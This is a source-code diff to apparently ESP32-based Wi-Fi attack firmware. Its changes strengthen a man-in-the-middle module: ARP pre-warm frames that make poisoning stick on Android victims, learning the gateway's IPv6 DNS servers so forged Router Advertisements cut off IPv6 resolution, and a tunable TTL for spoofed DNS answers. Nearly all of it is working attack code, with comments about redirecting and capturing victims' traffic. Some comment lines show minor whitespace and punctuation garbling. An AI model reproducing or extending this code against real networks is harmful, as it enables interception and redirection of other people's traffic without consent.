@@ -26,7 +26,7 @@
  */
 
 #include "net_spoof.h"
-#include "core/dev/tunables.h" // task 1: mitm.arp_restore_on_stop
+#include "core/dev/tunables.h" // mitm.arp_restore_on_stop
 #include "net_spoof_cert.h"
 
 #include "core/wifi/wifi_common.h"
@@ -83,8 +83,8 @@ struct NetSpoofPair {
     uint32_t since;
 };
 
-// --- target / pair storage -------------------------------------------------
-// These were fixed arrays in .bss, sized for a handful of hosts. "All devices"
+ // -- target / pair storage -------------------------------------------------
+ // These were fixed arrays in.bss, sized for a handful of hosts. "All devices"
 // on a /24 means ~200 pairs, and at 24 B per pair plus 48 B per target that is
 // ~17 KB of INTERNAL DRAM - the memory the Wi-Fi/BLE bring-up and the MITM page
 // itself have to fit into. Allocate both tables from PSRAM on first use, with a
@@ -148,6 +148,22 @@ static bool s_httpsOwnsDns = false;
 static httpd_handle_t s_httpsServer = NULL;
 static uint32_t s_dnsQueries = 0;
 static uint32_t s_dnsAnswers = 0;
+
+/// Pinned-answer TTL in seconds (`mitm.dns_ttl`), forced to 0 once the engine
+/// is stopping so a query already in the queue cannot be cached by a client
+/// that is about to get its real resolver back.
+static volatile bool s_dnsTtlZero = false;
+static uint32_t _dnsPinnedTtl() {
+    if (s_dnsTtlZero) return 0;
+    bool found = false;
+    int32_t v = tuneGetByName("mitm.dns_ttl", &found);
+    if (!found) return 5;
+    if (v < 0) v = 0;
+    if (v > 300) v = 300; // DNS caches clamp large TTLs anyway; keep it sane
+    // 32-bit on purpose: this used to be uint8_t, and the 300 s maximum wrapped
+    // to 44 s on the wire (caught by tools/tests/t55_mitm_batch.py).
+    return (uint32_t)v;
+}
 // Observe-only (recon) mode: the hook records what a frame says and bridges it
 // untouched, so a payload that arms no rule can still show the traffic without
 // redirecting anybody. See netspoof_observe_start().
@@ -179,7 +195,7 @@ static volatile uint32_t s_ipv6Dropped = 0;
 static bool _mitmFallbackGuard() { return s_httpActive || s_httpsActive || s_dnsActive; }
 
 // The capture ring is scratch data (the last eight intercepted frames) and used
-// to sit in .bss: eight entries of ~530 B = 4.2 KB of INTERNAL DRAM for the
+ // to sit in.bss: eight entries of ~530 B = 4.2 KB of INTERNAL DRAM for the
 // whole boot, which is the memory the Wi-Fi/BLE bring-up and the MITM page
 // itself have to fit into. Allocate it from PSRAM on first use instead; the
 // internal heap is only the fallback. Called from the service task, never from
@@ -209,7 +225,7 @@ static struct netif *s_hookedNetif = NULL;
 static uint8_t s_myMac[6] = {0};
 static uint8_t s_bcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
 
-// --- transparent forwarding ------------------------------------------------
+ // -- transparent forwarding ------------------------------------------------
 // With the ARP poison up, every frame a victim sends to its "gateway" arrives
 // here. Forwarding puts those frames back on the air toward the real gateway
 // (and the replies back toward the victim) with the MACs rewritten, which is
@@ -348,7 +364,7 @@ static bool _isZeroMac(const uint8_t *m) {
 /// Wire-order 32-bit of an IPAddress (same byte order as the network).
 static uint32_t _ip32(const IPAddress &ip) { return (uint32_t)ip; }
 
-// --- checksums (16-bit ones-complement, fed with wire-order data) ---------
+ // -- checksums (16-bit ones-complement, fed with wire-order data) ---------
 
 static uint32_t _sum16(const uint8_t *data, size_t len, uint32_t acc) {
     size_t i = 0;
@@ -389,7 +405,7 @@ static uint32_t _rd32(const uint8_t *p) {
 // 2. Ethernet frame transmit
 // ===========================================================================
 
-// ---------------------------------------------------------------------------
+ // --------------------------------------------------------------------------
 // mbedtls allocator: the TLS handshake needs ~32 KB of record buffers, and the
 // prebuilt mbedtls in this Arduino build calls plain calloc() (internal RAM)
 // because CONFIG_MBEDTLS_EXTERNAL_MEM_ALLOC is off. With the Wi-Fi driver up
@@ -451,7 +467,7 @@ static bool _txEth(
  * @param senderMac/senderIp the (possibly forged) ARP sender pair
  * @param targetMac/targetIp the ARP target pair
  */
-// Task 1, phase 3: patchable slot mitm_build_frame. The ARP frame builder is
+ // patchable slot mitm_build_frame. The ARP frame builder is
 // the hot path of a MITM run; the thunk keeps every call site on the hook.
 __attribute__((noinline)) static bool _sendArp(
     const uint8_t ethDst[6], const uint8_t senderMac[6], const uint8_t senderIp[4],
@@ -464,11 +480,14 @@ __attribute__((noinline)) static bool _sendArp(
     );
 }
 
-__attribute__((noinline, used)) bool mitm_build_frame_body(
-    const uint8_t ethDst[6], const uint8_t senderMac[6], const uint8_t senderIp[4],
-    const uint8_t targetMac[6], const uint8_t targetIp[4], uint16_t opcode, int repeat
+/// Lay out one ARP frame and return its length.
+///
+/// Split out of mitm_build_frame_body so the pre-warm path and the console
+/// self-test build exactly the bytes that go on the air.
+static size_t _buildArpFrame(
+    uint8_t *frame, const uint8_t ethDst[6], const uint8_t senderMac[6], const uint8_t senderIp[4],
+    const uint8_t targetMac[6], const uint8_t targetIp[4], uint16_t opcode
 ) {
-    uint8_t frame[42];
     memcpy(frame, ethDst, 6);
     memcpy(frame + 6, s_myMac, 6);
     _put16(frame + 12, 0x0806); // ARP
@@ -483,6 +502,15 @@ __attribute__((noinline, used)) bool mitm_build_frame_body(
     memcpy(arp + 14, senderIp, 4);
     memcpy(arp + 18, targetMac, 6);
     memcpy(arp + 24, targetIp, 4);
+    return 42;
+}
+
+__attribute__((noinline, used)) bool mitm_build_frame_body(
+    const uint8_t ethDst[6], const uint8_t senderMac[6], const uint8_t senderIp[4],
+    const uint8_t targetMac[6], const uint8_t targetIp[4], uint16_t opcode, int repeat
+) {
+    uint8_t frame[42];
+    _buildArpFrame(frame, ethDst, senderMac, senderIp, targetMac, targetIp, opcode);
 
     bool any = false;
     for (int i = 0; i < repeat; i++) {
@@ -947,6 +975,36 @@ static bool _pairAdd(
     _unlock();
 
     if (s_arpSince == 0) s_arpSince = millis();
+    // Pre-warm both neighbour caches with the *real* identities before the
+    // claim: right after a reboot the victim has no entry for its gateway, and
+    // Android ignores an unsolicited reply for an address it does not have yet
+    // (the same reason `_poisonPair` repeats every claim as a request). Two ARP
+    // requests carrying the real MACs install the entry, so the poison that
+    // follows updates a warm entry instead of racing a cold cache.
+    {
+        uint8_t tIp[4], gIp[4];
+        uint32_t th = _ip32(target), gh = _ip32(gw);
+        memcpy(tIp, &th, 4);
+        memcpy(gIp, &gh, 4);
+        // Two frames per direction, 2 ms apart, were the first cut. Measured
+        // on the Android 13 test phone (2026-11-20) it never saw them: the
+        // request landed in the victim's power-save turnaround right after its
+        // own ARP reply, so the gateway entry stayed on the router and the
+        // poison below had no warm entry to update. Four frames per direction
+        // survive that window. The transmit result is logged because
+        // `_sendArp` used to fail silently and nothing on the console could
+        // tell "sent" from "dropped".
+        bool toTarget = _sendArp(tMac, gMac, gIp, tMac, tIp, ARP_OP_REQUEST, 4); // target: gateway is real
+        bool toGateway = _sendArp(gMac, tMac, tIp, gMac, gIp, ARP_OP_REQUEST, 4); // gateway: target is real
+        vTaskDelay(pdMS_TO_TICKS(20));
+        Serial.printf(
+            "[NETSPOOF] arp pre-warm: %s <-> %s tx=%d/%d\n",
+            _macStr(tMac).c_str(),
+            _macStr(gMac).c_str(),
+            toTarget ? 1 : 0,
+            toGateway ? 1 : 0
+        );
+    }
     // A larger burst makes the first poison stick, but 200 pairs x 5 rounds is
     // 2000 frames in one go: above a couple of dozen pairs two rounds are
     // enough, because the periodic re-poison pass keeps them fresh anyway.
@@ -982,7 +1040,7 @@ bool netspoof_arp_start(const IPAddress &target, const IPAddress &gateway, Strin
         // resolve that follows (dozing radios, and routers that relay a
         // broadcoast to every client while dropping some unicast). The scan
         // already holds the MAC, so rescan and pair from it instead of refusing
-        // - "target did not answer ARP" used to end the run while `arp` listed
+ // "target did not answer ARP" used to end the run while `arp` listed
         // the very same address a second later.
         String scanErr;
         netspoof_scan_targets(6000, scanErr);
@@ -1245,7 +1303,7 @@ static bool _looksHttp(const char *txt, uint16_t len) {
            memcmp(txt, "CONN", 4) == 0;
 }
 
-// --- bridge helpers -------------------------------------------------------
+ // -- bridge helpers -------------------------------------------------------
 
 /// Remember IP -> MAC for a host whose traffic passes through this board.
 /// Called from the layer-2 hook (both cores), so the table is guarded by a
@@ -1350,10 +1408,58 @@ static void _linkLocalFromMac(const uint8_t *mac, uint8_t out[16]) {
     out[15] = mac[5];
 }
 
-/// One Router Advertisement: 16-byte RA header + one 24-byte RDNSS option.
-#define NETSPOOF_RA_LEN 40
-/// Whole ethernet frame carrying it (14 eth + 40 IPv6 + NETSPOOF_RA_LEN).
-#define NETSPOOF_RA_FRAME (14 + 40 + NETSPOOF_RA_LEN)
+/// One RDNSS option is 24 bytes (type, length, reserved, lifetime, address)
+/// and the RA header is 16; up to three learned resolvers are echoed.
+#define NETSPOOF_RA_HDR 16
+#define NETSPOOF_RA_OPT 24
+#define NETSPOOF_RA_MAX_DNS 3
+#define NETSPOOF_RA_MAX_LEN (NETSPOOF_RA_HDR + NETSPOOF_RA_OPT * NETSPOOF_RA_MAX_DNS)
+/// Whole ethernet frame carrying the largest RA (14 eth + 40 IPv6 + RA).
+#define NETSPOOF_RA_FRAME (14 + 40 + NETSPOOF_RA_MAX_LEN)
+
+/// RDNSS addresses the gateway actually advertised, learned from its own RAs.
+///
+/// The EUI-64 guess this used to name is wrong on a router with stable-privacy
+/// addressing, and an RDNSS option that names the wrong server retires nothing:
+/// the client keeps the resolver it was really given and keeps resolving over
+/// IPv6. Every RA the hook sees is parsed here (before the guard drops the
+/// frame), so the retire advertisement names the addresses the clients have.
+static uint8_t s_raDns[NETSPOOF_RA_MAX_DNS][16];
+static volatile int s_raDnsCount = 0;
+
+static void _raDnsLearn(const uint8_t *ip6, size_t avail) {
+    if (!ip6 || avail < 40 + NETSPOOF_RA_HDR) return;
+    uint16_t plen = ((uint16_t)ip6[4] << 8) | ip6[5];
+    if (ip6[6] != 58 || plen < NETSPOOF_RA_HDR) return; // ICMPv6 only
+    if (ip6[40] != 134) return;                         // Router Advertisement
+    size_t end = 40u + plen;
+    if (end > avail) end = avail;
+    size_t off = 40 + NETSPOOF_RA_HDR;
+    while (off + 8 <= end) {
+        uint8_t type = ip6[off];
+        size_t len = (size_t)ip6[off + 1] * 8;
+        if (len < 8) break;
+        if (type == 25 && len >= 24 && off + 24 <= end) {
+            const uint8_t *addr = ip6 + off + 8;
+            int n = s_raDnsCount;
+            bool dup = false;
+            for (int i = 0; i < n; i++)
+                if (memcmp(s_raDns[i], addr, 16) == 0) dup = true;
+            if (!dup && n < NETSPOOF_RA_MAX_DNS) {
+                memcpy(s_raDns[n], addr, 16);
+                s_raDnsCount = n + 1;
+            }
+        }
+        off += len;
+    }
+}
+
+static int _raDnsSnapshot(uint8_t out[NETSPOOF_RA_MAX_DNS][16]) {
+    int n = s_raDnsCount;
+    if (n > NETSPOOF_RA_MAX_DNS) n = NETSPOOF_RA_MAX_DNS;
+    for (int i = 0; i < n; i++) memcpy(out[i], s_raDns[i], 16);
+    return n;
+}
 
 /**
  * @brief Build a Router Advertisement that retires the gateway's IPv6 service.
@@ -1387,8 +1493,16 @@ static void _linkLocalFromMac(const uint8_t *mac, uint8_t out[16]) {
  */
 static uint16_t _buildRaRetire(uint8_t *frame, size_t cap, const uint8_t *dstMac, const uint8_t *gwMac) {
     if (!frame || !dstMac || !gwMac) return 0;
-    if (cap < NETSPOOF_RA_FRAME) return 0;
-    size_t total = NETSPOOF_RA_FRAME;
+    uint8_t dns[NETSPOOF_RA_MAX_DNS][16];
+    memset(dns, 0, sizeof(dns));
+    int dnsCount = _raDnsSnapshot(dns);
+    if (dnsCount == 0) { // nothing learned yet: keep the EUI-64 guess
+        _linkLocalFromMac(gwMac, dns[0]);
+        dnsCount = 1;
+    }
+    uint16_t raLen = (uint16_t)(NETSPOOF_RA_HDR + NETSPOOF_RA_OPT * dnsCount);
+    size_t total = 14u + 40u + raLen;
+    if (cap < total) return 0;
     memset(frame, 0, total);
     memcpy(frame, dstMac, 6);
     memcpy(frame + 6, s_myMac, 6);
@@ -1401,8 +1515,9 @@ static uint16_t _buildRaRetire(uint8_t *frame, size_t cap, const uint8_t *dstMac
 
     uint8_t *ip6 = frame + 14;
     ip6[0] = 0x60;
-    ip6[5] = (uint8_t)(NETSPOOF_RA_LEN & 0xFF); // ICMPv6 payload length
-    ip6[6] = 58;                                // next header: ICMPv6
+    ip6[4] = (uint8_t)(raLen >> 8);
+    ip6[5] = (uint8_t)(raLen & 0xFF); // ICMPv6 payload length
+    ip6[6] = 58;                      // next header: ICMPv6
     ip6[7] = 255;                               // hop limit for ND
     memcpy(ip6 + 8, src, 16);
     memcpy(ip6 + 24, dst, 16);
@@ -1410,24 +1525,28 @@ static uint16_t _buildRaRetire(uint8_t *frame, size_t cap, const uint8_t *dstMac
     uint8_t *ra = ip6 + 40;
     ra[0] = 134;  // Router Advertisement
     ra[4] = 64;   // current hop limit
-    // ra[5] = 0   (flags: not managed, no other-config - nothing to renew)
+ // ra[5] = 0 (flags: not managed, no other-config - nothing to renew)
     // ra[6..7] = 0 -> router lifetime 0: "not a default router anymore"
 
-    // RDNSS option (RFC 8106): type 25, length 3 (24 bytes), lifetime 0, and
-    // the server address the client must forget.
-    uint8_t *rdnss = ra + 16;
-    rdnss[0] = 25;
-    rdnss[1] = 3;
-    // rdnss[2..3] reserved, rdnss[4..7] lifetime 0
-    memcpy(rdnss + 8, src, 16);
+    // One RDNSS option (RFC 8106) per known resolver: type 25, length 3
+    // (24 bytes), lifetime 0, and the address the client must forget. Using
+    // the addresses from the router's own advertisements is what makes the
+    // retirement land; `src` (the EUI-64 guess) is only the fallback above.
+    for (int i = 0; i < dnsCount; i++) {
+        uint8_t *rdnss = ra + NETSPOOF_RA_HDR + i * NETSPOOF_RA_OPT;
+        rdnss[0] = 25;
+        rdnss[1] = 3;
+        // rdnss[2..3] reserved, rdnss[4..7] lifetime 0 (frame is zeroed)
+        memcpy(rdnss + 8, dns[i], 16);
+    }
 
     // ICMPv6 checksum over the IPv6 pseudo-header + the whole ICMPv6 message.
     uint32_t acc = 0;
     acc = _sum16(src, 16, acc);
     acc = _sum16(dst, 16, acc);
-    acc += NETSPOOF_RA_LEN; // upper-layer packet length
-    acc += 58;              // next header
-    acc = _sum16(ra, NETSPOOF_RA_LEN, acc);
+    acc += raLen; // upper-layer packet length
+    acc += 58;    // next header
+    acc = _sum16(ra, raLen, acc);
     _put16(ra + 2, _finish16(acc));
 
     return (uint16_t)total;
@@ -1439,6 +1558,79 @@ static bool _sendRaRetire(const uint8_t *dstMac, const uint8_t *gwMac) {
     uint16_t len = _buildRaRetire(frame, sizeof(frame), dstMac, gwMac);
     if (!len) return false;
     return _tx(frame, len);
+}
+
+/**
+ * @brief Deterministic checks for the three hardening knobs, run from the console.
+ *
+ * Builds the frames instead of hoping a live target is present: the RA is
+ * parsed back for its router lifetime, RDNSS count and zero lifetimes, the
+ * pinned DNS answer for the TTL the tunable asked for, and the ARP pre-warm
+ * pair for the real identities it must carry. `mitm selftest` prints the
+ * lines and tools/tests/t55_mitm_batch.py asserts on them (and recomputes the
+ * ICMPv6 checksum from the hex).
+ */
+String netspoof_selftest() {
+    String out;
+
+    uint8_t victim[6] = {0x02, 0x11, 0x22, 0x33, 0x44, 0x55};
+    uint8_t gw[6] = {0x02, 0xAA, 0xBB, 0xCC, 0xDD, 0xEE};
+    uint8_t raFrame[NETSPOOF_RA_FRAME];
+    uint16_t raLen = _buildRaRetire(raFrame, sizeof(raFrame), victim, gw);
+    uint16_t routerLifetime = 0xFFFF;
+    int rdnss = 0, zeroLifetimes = 0;
+    if (raLen >= 14 + 40 + NETSPOOF_RA_HDR) {
+        const uint8_t *ra = raFrame + 54; // 14 eth + 40 IPv6
+        routerLifetime = ((uint16_t)ra[6] << 8) | ra[7];
+        size_t off = NETSPOOF_RA_HDR, end = (size_t)raLen - 54;
+        while (off + 8 <= end) {
+            size_t olen = (size_t)ra[off + 1] * 8;
+            if (olen < 8) break;
+            if (ra[off] == 25 && olen >= 24) {
+                rdnss++;
+                if (ra[off + 4] == 0 && ra[off + 5] == 0 && ra[off + 6] == 0 && ra[off + 7] == 0)
+                    zeroLifetimes++;
+            }
+            off += olen;
+        }
+    }
+    out += "selftest RA len=" + String(raLen) + " router_lifetime=" + String(routerLifetime) +
+           " rdnss=" + String(rdnss) + " zero=" + String(zeroLifetimes) + " hex=";
+    for (uint16_t i = 0; i < raLen && i < 180; i++) {
+        char b[3];
+        snprintf(b, sizeof(b), "%02x", raFrame[i]);
+        out += b;
+    }
+    out += "\n";
+
+    uint8_t tIp[4] = {192, 168, 1, 9}, gIp[4] = {192, 168, 1, 1};
+    uint8_t f[42];
+    _buildArpFrame(f, victim, gw, gIp, victim, tIp, ARP_OP_REQUEST);
+    uint16_t op = ((uint16_t)f[20] << 8) | f[21];
+    bool targetOk = memcmp(f + 22, gw, 6) == 0 && memcmp(f + 28, gIp, 4) == 0 && memcmp(f + 38, tIp, 4) == 0;
+    _buildArpFrame(f, gw, victim, tIp, gw, gIp, ARP_OP_REQUEST);
+    bool gatewayOk = memcmp(f + 22, victim, 6) == 0 && memcmp(f + 28, tIp, 4) == 0;
+    out += "selftest ARP op=" + String(op) + " target_dir=" + String(targetOk ? 1 : 0) +
+           " gateway_dir=" + String(gatewayOk ? 1 : 0) + "\n";
+
+    uint8_t dns[512];
+    uint32_t ttl = _dnsPinnedTtl();
+    size_t dlen = wifi_build_dns_response(dns, sizeof(dns), 0x1234, "selftest.invalid", "192.0.2.7", ttl);
+    uint32_t answerTtl = 0xFFFFFFFF;
+    size_t qEnd = 12;
+    int guard = 0;
+    if (dlen > 12) {
+        while (qEnd < dlen && dns[qEnd] != 0 && guard++ < 120) qEnd += (size_t)dns[qEnd] + 1;
+        qEnd += 1 + 4; // root label, qtype, qclass
+        if (qEnd + 10 <= dlen) { // answer name pointer(2) type(2) class(2) ttl(4)
+            size_t t = qEnd + 6;
+            answerTtl = ((uint32_t)dns[t] << 24) | ((uint32_t)dns[t + 1] << 16) |
+                        ((uint32_t)dns[t + 2] << 8) | dns[t + 3];
+        }
+    }
+    out += "selftest DNS pttl=" + String(ttl) + " answer_ttl=" + String(answerTtl) +
+           " len=" + String(dlen) + "\n";
+    return out;
 }
 
 /**
@@ -1612,6 +1804,9 @@ static err_t _nsInputHook(struct pbuf *p, struct netif *inp) {
     // so the fallback is unconditional instead of a hope. Our own frames were
     // already excluded above by source MAC, and the RA is TX, so it is unaffected.
     if (etherType == 0x86DD) {
+        // Learn the resolvers the gateway advertises before the guard drops the
+        // frame; the retire RA names exactly these addresses with lifetime 0.
+        _raDnsLearn(scratch + 14, total > 14 ? total - 14 : 0);
         if (_mitmFallbackGuard()) {
             s_ipv6Dropped++;
             pbuf_free(p);
@@ -1684,7 +1879,7 @@ static err_t _nsInputHook(struct pbuf *p, struct netif *inp) {
             return ERR_OK;
         }
         // Not DNS, or DNS nobody in this engine answers: bridge it when
-        // forwarding is on (NTP, DHCP renewals, game traffic, ...).
+ // forwarding is on (NTP, DHCP renewals, game traffic,...).
         if ((dstPort != 53 || !s_dnsActive) && _bridgeFrame(scratch, total, srcIp, dstIp)) {
             pbuf_free(p);
             return ERR_OK;
@@ -2077,7 +2272,7 @@ static void _capturePush(const NetSpoofSlot *slot, const char *method, const cha
     _capturePushEx(slot->kind, slot->srcIp, m.c_str(), method, host, path, snippet, action);
 }
 
-// --- DNS rules ------------------------------------------------------------
+ // -- DNS rules ------------------------------------------------------------
 
 static bool _dnsRuleMatch(const NetSpoofRule &r, const String &name) {
     if (r.wildcard) return true;
@@ -2336,13 +2531,12 @@ static void _handleDns(NetSpoofSlot *slot) {
         return;
     }
 
-    // A pinned answer must not outlive the run: with a 300 s TTL the client kept
-    // the board's address in its DNS cache for five minutes after `mitm stop`,
-    // so the network looked dead long after ARP had been restored. Five seconds
-    // is long enough to cover one page load and short enough that the real
-    // resolver takes over immediately when the engine stops.
+    // A pinned answer must not outlive the run. The TTL is `mitm.dns_ttl`
+    // (seconds, default 5): long enough to cover one page load, short enough
+    // that the real resolver takes over when the engine stops. A stop forces 0
+    // for anything still queued, so the last answer cannot be cached at all.
     size_t payloadLen = wifi_build_dns_response(
-        s_l4b, sizeof(s_l4b), txid, name, answer.toString().c_str(), 5
+        s_l4b, sizeof(s_l4b), txid, name, answer.toString().c_str(), _dnsPinnedTtl()
     );
     if (payloadLen == 0) return;
 
@@ -2354,7 +2548,7 @@ static void _handleDns(NetSpoofSlot *slot) {
     }
 }
 
-// --- HTTP rules -----------------------------------------------------------
+ // -- HTTP rules -----------------------------------------------------------
 
 static bool _httpRuleMatch(const NetSpoofRule &r, const String &host, const String &url) {
     if (r.wildcard) return true;
@@ -2420,7 +2614,7 @@ static void _parseHttp(
     if (host.length() > 47) host = host.substring(0, 47);
 }
 
-/// Build "HTTP/1.1 302 Found ..." style responses into @p out.
+ /// Build "HTTP/1.1 302 Found..." style responses into @p out.
 static size_t _buildHttpResponse(
     char *out, size_t cap, int status, const char *reason, const char *contentType, const String &body,
     const String &location
@@ -2900,7 +3094,7 @@ static void _svcStopIfIdle() {
     }
 }
 
-// --- Observe-only recon ---------------------------------------------------
+ // -- Observe-only recon ---------------------------------------------------
 
 bool netspoof_observe_active() { return s_observe; }
 
@@ -3006,6 +3200,7 @@ bool netspoof_dns_start(String &err) {
     }
     _svcStart();
     _hookInstall();
+    s_dnsTtlZero = false;
     s_dnsActive = true;
     err = "";
     return true;
@@ -3018,6 +3213,7 @@ bool netspoof_dns_stop(String &err) {
     // underneath it would silently break every HTTPS redirect; HTTPS stop
     // releases the responder when it no longer needs it.
     if (s_httpsActive) return true;
+    s_dnsTtlZero = true; // anything still queued answers with TTL 0
     s_dnsActive = false;
     if (!s_httpActive) _hookUninstall();
     _svcStopIfIdle();
@@ -3096,7 +3292,7 @@ void netspoof_dns_add_passthrough(const String &host) {
 
 void netspoof_dns_clear_passthrough() { s_passCount = 0; }
 
-// --- transparent forwarding API -------------------------------------------
+ // -- transparent forwarding API -------------------------------------------
 
 bool netspoof_forward_start(String &err) {
     if (!WiFi.isConnected()) {
@@ -3506,7 +3702,7 @@ void netspoof_cleanup() {
     s_dnsActive = false;
     s_httpActive = false;
     _hookUninstall();
-    // Task 1 tunable `mitm.arp_restore_on_stop` (default 1 = the old behaviour).
+ // tunable `mitm.arp_restore_on_stop` (default 1 = the old behaviour).
     // Off is a deliberate debugging choice that leaves the victims' ARP caches
     // pointed at us after the run - never the default, because it strands hosts.
     if (tuneGetByName("mitm.arp_restore_on_stop", nullptr)) netspoof_arp_restore_all();
